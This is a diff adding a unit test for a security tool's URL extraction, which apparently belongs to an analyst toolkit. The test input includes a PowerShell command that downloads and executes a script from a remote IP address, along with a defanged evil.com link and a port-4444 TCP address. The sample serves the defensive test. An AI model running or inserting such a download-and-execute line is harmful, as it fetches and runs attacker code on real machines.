@@ -208,6 +208,19 @@ function test(name, fn) {
     assert.ok(!(`agent2_url_url_${target}` in bg.storageData), 'stale no-hit aggregate dropped so the next enrichment sees the scan');
   });
 
+  // ---------------------------------------------------------------- tools x extract
+  console.log('\n--- URL unfurl tool vs extraction ---');
+
+  await test('Tools > URL "Extract URLs" trims like the analyzer (no trailing quote/paren/punctuation)', () => {
+    harness.document.getElementById('urlUnfurlInput').value =
+      "IEX(New-Object Net.WebClient).DownloadString('http://45.137.21.9/a.ps1'); see (http://b.com/y). hxxps[:]//evil[.]com/x, tcp://1.2.3.4:4444";
+    toolkit.renderExtractedUrls();
+    const html = harness.document.getElementById('urlUnfurlResults').innerHTML;
+    const found = [...html.matchAll(/<span><\/span><span>([^<]*)<\/span>/g)].map((x) => x[1]);
+    assert.strictEqual(JSON.stringify(found), JSON.stringify(['http://45.137.21.9/a.ps1', 'http://b.com/y', 'https://evil.com/x', 'tcp://1.2.3.4:4444']), html);
+    assert.ok(html.includes('<span>URLs found</span><span>4</span>'), html);
+  });
+
   // __MORE_TESTS__
 
   console.log('\nTest Summary:');
